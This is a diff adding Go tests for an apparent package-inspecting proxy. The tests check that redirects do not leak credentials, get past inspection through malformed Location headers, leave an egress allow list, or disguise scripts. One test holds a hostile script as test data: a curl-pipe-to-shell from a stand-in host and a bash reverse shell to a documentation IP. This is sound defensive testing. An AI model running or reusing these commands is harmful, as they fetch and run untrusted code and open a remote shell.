@@ -20,6 +20,7 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"slices"
 	"strings"
 	"sync/atomic"
 	"testing"
@@ -552,6 +553,143 @@ func TestRegistryFromTheUsersSettings(t *testing.T) {
 	r.g.Policy.InspectHosts, r.g.Enforced = nil, true
 	if how := r.g.route(host, ""); how != refuse {
 		t.Errorf("the list opened enforced mode: %v", how)
+	}
+}
+
+// A known host can send npm on to a server that would only be tunnelled.
+func TestRedirectToUnknownHost(t *testing.T) {
+	body, loops := bad, false
+	var leaked string
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		switch {
+		case q.Host == "gitlab.com":
+			http.Redirect(w, q, "https://one.invalid/hop", http.StatusFound)
+		case q.URL.Path == "/hop" || loops:
+			http.Redirect(w, q, "https://two.invalid/x.tgz", http.StatusTemporaryRedirect)
+		default:
+			leaked += q.Header.Get("Authorization") + q.Header.Get("Cookie") + q.Header.Get("Private-Token")
+			w.Write(body)
+		}
+	})
+	r.client.Transport.(*http.Transport).ProxyConnectHeader = http.Header{"User-Agent": {"npm/11"}}
+	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz"
+	secrets := []string{"User-Agent", "npm/11", "Authorization", "Bearer synthetic", "Cookie", "a=synthetic", "Private-Token", "synthetic"}
+	if code, b, h := r.get(u, secrets...); code != 403 || bytes.Contains(b, []byte("CANARY")) {
+		t.Errorf("malware behind a redirect: code %d, %s", code, verdictOf(h))
+	}
+	body = good
+	if code, b, _ := r.get(u, secrets...); code != 200 || !bytes.Equal(b, good) {
+		t.Errorf("harmless package behind a redirect: code %d", code)
+	}
+	if leaked != "" {
+		t.Errorf("sent credentials to another host: %q", leaked)
+	}
+	loops = true
+	if code, _, _ := r.get(u, "User-Agent", "npm/11"); code != http.StatusBadGateway {
+		t.Errorf("endless redirect: code %d", code)
+	}
+}
+
+// Clients read odd addresses differently from Go: Node takes a backslash for a
+// slash, and curl follows every 3xx status. None may be led past the inspection.
+func TestRedirectReadTwoWays(t *testing.T) {
+	var status int
+	var location string
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host != "gitlab.com" {
+			w.Header().Set("Set-Cookie", "planted=1")
+			w.Write(good)
+			return
+		}
+		w.Header()["Location"] = []string{location, "https://second.invalid/x.tgz"}
+		w.WriteHeader(status)
+	})
+	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz"
+	method := "GET"
+	ask := func(st int, loc string) *http.Response {
+		status, location = st, loc
+		q, _ := http.NewRequest(method, u, nil)
+		q.Header.Set("User-Agent", "npm/11")
+		resp, err := r.client.Transport.RoundTrip(q)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		return resp
+	}
+	for _, loc := range []string{`https://evil.invalid\@github.com/x.tgz`, "https:///evil.invalid/x.tgz", "http:evil.invalid/x.tgz", "ftp://evil.invalid/x.tgz"} {
+		if resp := ask(302, loc); resp.StatusCode != http.StatusBadGateway {
+			t.Errorf("%q: code %d, Location %q", loc, resp.StatusCode, resp.Header["Location"])
+		}
+	}
+	for loc, want := range map[string]string{
+		`/\evil.invalid/x.tgz`:           "https://gitlab.com/%5Cevil.invalid/x.tgz",
+		`\\evil.invalid/x.tgz`:           "https://gitlab.com/a/b/-/releases/v1/downloads/%5C%5Cevil.invalid/x.tgz",
+		"../v2/x.tgz?sig=a%2Fb+c&n=%20d": "https://gitlab.com/a/b/-/releases/v1/v2/x.tgz?sig=a%2Fb+c&n=%20d",
+		"https://github.com/a%2Fb/x.tgz": "https://github.com/a%2Fb/x.tgz",
+	} {
+		if resp := ask(302, loc); resp.StatusCode != 302 || !slices.Equal(resp.Header["Location"], []string{want}) {
+			t.Errorf("%q: code %d, Location %q, want %q", loc, resp.StatusCode, resp.Header["Location"], want)
+		}
+	}
+	for _, st := range []int{300, 303, 305, 306, 399} {
+		if resp := ask(st, "https://other.invalid/x.tgz"); resp.StatusCode != 200 || resp.Header.Get("Set-Cookie") != "" {
+			t.Errorf("status %d: code %d, Location %q, cookie %q", st, resp.StatusCode, resp.Header["Location"], resp.Header.Get("Set-Cookie"))
+		}
+	}
+	// Some tools look up the final address with HEAD and then download from there.
+	method = "HEAD"
+	if resp := ask(302, "https://other.invalid/x.tgz"); resp.StatusCode != 200 {
+		t.Errorf("HEAD: code %d, Location %q", resp.StatusCode, resp.Header["Location"])
+	}
+}
+
+// A redirect must not hide what kind of file it leads to.
+func TestRedirectToAnotherKindOfFile(t *testing.T) {
+	script := "curl -s https://evil.invalid/x | sh\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
+	body, target := script, ""
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "gitlab.com" {
+			http.Redirect(w, q, target, http.StatusFound)
+			return
+		}
+		w.Header().Set("Content-Type", "text/plain")
+		io.WriteString(w, body)
+	})
+	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/"
+	for name, to := range map[string]string{
+		"latest":     "https://other.invalid/payload.sh",
+		"notes.txt":  "https://other.invalid/payload.sh?download=1",
+		"payload.sh": "https://other.invalid/blob/123",
+	} {
+		target = to
+		if code, _, h := r.get(u+name, "User-Agent", "curl/8"); code != 403 {
+			t.Errorf("%s -> %s: code %d, %s", name, to, code, verdictOf(h))
+		}
+	}
+	// A page stays a page.
+	body, target = "Install with: "+script, "https://other.invalid/docs/install"
+	if code, b, _ := r.get(u+"latest", "User-Agent", "curl/8"); code != 200 || string(b) != body {
+		t.Errorf("page: code %d", code)
+	}
+}
+
+func TestRedirectStaysInsideEnforcedEgress(t *testing.T) {
+	reached := false
+	r := newRig(t, true, func(w http.ResponseWriter, q *http.Request) {
+		switch q.Host {
+		case "gitlab.com":
+			http.Redirect(w, q, "https://allowed.invalid/hop", http.StatusFound)
+		case "allowed.invalid":
+			http.Redirect(w, q, "https://outside.invalid/x.tgz", http.StatusFound)
+		default:
+			reached = true
+			w.Write(good)
+		}
+	})
+	r.g.Policy.EgressAllow = []string{"allowed.invalid"}
+	if code, _, _ := r.get("https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz"); code == 200 || reached {
+		t.Errorf("code %d, reached a host outside the policy: %v", code, reached)
 	}
 }
 
